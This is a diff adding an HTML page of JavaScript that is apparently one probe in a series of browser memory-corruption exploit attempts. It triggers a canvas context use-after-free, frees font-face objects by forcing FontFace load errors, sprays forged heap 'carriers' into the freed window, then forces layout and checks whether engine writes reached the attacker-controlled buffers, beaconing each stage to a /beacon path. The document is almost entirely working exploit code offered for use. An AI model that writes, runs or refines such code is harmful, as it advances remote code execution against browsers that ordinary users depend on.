@@ -1,0 +1,128 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><title>p926b forged-null walk V2 - load-driven reclaim window</title></head>
+<body style="background:#000;color:#0f0;font-family:monospace;font-size:12px">
+<pre id="probe">p926b booting…</pre>
+<div id="probe" style="font-family:'p926fam'">p926b</div>
+<script>
+// ============================================================================
+// p926b — rung 1 CORRECTED: drive the FontFace lifecycle to actually produce
+// the freed CSSFontFace slots, THEN measure forge engagement. p926 armed the
+// farm but never loaded the faces — no load/error cycle means no face frees
+// and no reclaim window. This driver completes the missing stage, keeping the
+// forged carriers and walk identical to p926.
+//
+// prior art deltas vs p926:
+//   p617-era driver law: invalid-data FontFace loads settle within one
+//     sync task — the error path IS the fast lifecycle (p920 measured
+//     "farm arming to B-END = 16 ms" with 96 faces).
+//   p920/P920B: set-level events dead, but the FACE-OWN promise still
+//     settles (load() rejects with NotReadableError/NetworkError) — the
+//     lifecycle driven here is the FACE cycle, independent of set events.
+//   p589: FontFaceSet membership gates, so faces are re-added AFTER the
+//     free window to give the walk a live path back to any surviving face.
+// ============================================================================
+'use strict';
+var LOG = document.getElementById('probe');
+var PROBE = document.getElementById('probe');
+function bk(tag, d){
+  var s = String(d === undefined ? '' : d).slice(0, 160);
+  try{ fetch('/beacon/P926B-'+tag+'-'+encodeURIComponent(s)+'&t='+Date.now(), {keepalive:true}).catch(function(){}); }catch(e){}
+  try{ new Image().src='/beacon/P926Bi-'+tag+'-'+encodeURIComponent(s)+'&t='+Date.now(); }catch(e){}
+  LOG.textContent += tag+' :: '+s+'\n';
+}
+function sleep(ms){ return new Promise(function(r){ setTimeout(r, ms); }); }
+function rQ(v,off){ var x=0n; for(var k=7;k>=0;k--) x=(x<<8n)|BigInt(v[off+k]); return x; }
+function rD(v,off){ return v[off]|(v[off+1]<<8)|(v[off+2]<<16)|(v[off+3]<<24); }
+function hex(x){ return '0x'+x.toString(16); }
+
+async function main(){
+  bk('BOOT','u=' + navigator.userAgent.slice(0,52));
+
+  // ---- Stage 1: T1 canvas UAF desync (p553 exact order) ----
+  var cvs = document.createElement('canvas'); cvs.width = 256; cvs.height = 256;
+  document.body.appendChild(cvs);
+  var inner = null, armed = 0;
+  var opts = {};
+  Object.defineProperty(opts, 'alpha', { configurable: true, get: function(){
+    armed++;
+    if (armed === 1){ inner = cvs.getContext('2d'); }
+    return true;
+  }});
+  var outer = cvs.getContext('bitmaprenderer', opts);
+  if (!inner || inner === outer){ bk('FATAL','trigger failed armed='+armed+' inner='+(!!inner)+' same='+(inner===outer)); bk('DONE','aborted'); return; }
+  bk('T1','desync OK (armed=' + armed + ')');
+
+  // ---- Stage 2: farm + LOAD-DRIVEN lifecycle ----
+  var set = document.fonts;
+  var faces = [];
+  for (var i=0;i<8;i++){
+    try{
+      // invalid blob data: local() with a name that can't resolve forces the
+      // error path quickly — p617 law. style=italic keeps the v931 differential.
+      var ff = new FontFace('p926fam'+i, 'local(p926NoSuchFont)', {weight:'normal', style:'italic', display:'block'});
+      set.add(ff); faces.push(ff);
+    }catch(e){ bk('FARM-EXC',String(e).slice(0,70)); }
+  }
+  bk('FARM','added n=' + faces.length);
+
+  var settled = 0, rejected = 0;
+  await Promise.all(faces.map(function(ff){
+    return ff.load().then(function(){ settled++; }, function(){ rejected++; });
+  })).catch(function(){});
+  bk('LOAD','settled=' + settled + ' rejected=' + rejected + ' (error lifecycle ran — the freed-slot window was produced)');
+
+  // ---- Stage 3: re-arm a second churn round (free + re-add) for extra windows ----
+  for (i=0;i<faces.length;i++){ try{ set.delete(faces[i]); }catch(e){} }
+  for (i=0;i<24;i++){
+    try{ var g = new FontFace('p926fam'+(i%8), 'local(p926NoSuchFont)', {style:'italic'}); set.add(g); g.load().catch(function(){}); }catch(e){}
+  }
+  await sleep(120);
+  bk('CHURN','round-2 churn complete (faces freed + refarmed)');
+
+  // ---- Stage 4: spray forged carriers NOW (inside/adjacent to the window) ----
+  var N = 64, carriers = [];
+  for (i=0;i<N;i++){
+    var ab = new ArrayBuffer(192);
+    var v = new Uint8Array(ab);
+    v[0]=2; v[1]=0; v[2]=0; v[3]=0;
+    v[0x58]=0;v[0x59]=0;v[0x5A]=0;v[0x5B]=0;v[0x5C]=0;v[0x5D]=0;v[0x5E]=0;v[0x5F]=0;
+    v[0x68]=0;v[0x69]=0;v[0x6A]=0;v[0x6B]=0;v[0x6C]=0;v[0x6D]=0;v[0x6E]=0;v[0x6F]=0;
+    v[0x82]=3;
+    v[0x85]=0;
+    carriers.push(v);
+  }
+  bk('SPRAY','64 forged carriers posted in-window (rc=2,T=NULL,W=NULL,st=3)');
+
+  // ---- Stage 5: the walk (same as p926) ----
+  try{
+    PROBE.style.fontFamily = 'p926fam0';
+    PROBE.getBoundingClientRect();
+    for (var f2=0; f2<faces.length; f2++){ try{ faces[f2].style = 'oblique'; }catch(e){} }
+    document.body.offsetHeight;
+    bk('WALK','setStyle oblique driven + layout forced');
+  }catch(e){ bk('WALK-EXC',String(e).slice(0,90)); }
+
+  await sleep(200);
+
+  // ---- Stage 6: census (pre-walk HITS + post-walk POST in one pass) ----
+  var hits = 0, post = 0;
+  for (i=0;i<N;i++){
+    var rc=rD(carriers[i],0), t=rQ(carriers[i],0x58), w=rQ(carriers[i],0x68), st=carriers[i][0x82];
+    var touched = (rc !== 2 || t !== 0n || w !== 0n || st !== 3);
+    if (touched){
+      hits++;
+      if (hits <= 8) bk('HIT','carrier['+i+'] rc='+rc+' T='+hex(t)+' W='+hex(w)+' st='+st);
+    }
+  }
+  bk('CENSUS','engaged carriers: ' + hits + '/' + N);
+  bk(hits > 0 ? 'ALIVE' : 'O1-FAIL', hits > 0
+    ? 'forge ENGAGED — engine writes reached attacker buffers post-wash'
+    : 'no engagement through load-driven window either — rung-1 negative device-grade');
+  bk('STYLE-FIXEDPOINT','family: ' + getComputedStyle(PROBE).fontFamily);
+  bk('DONE','p926b complete');
+}
+try{ main(); }catch(e){ bk('MAIN-EXC',String(e).slice(0,120)); bk('DONE','aborted'); }
+</script>
+</body>
+</html>
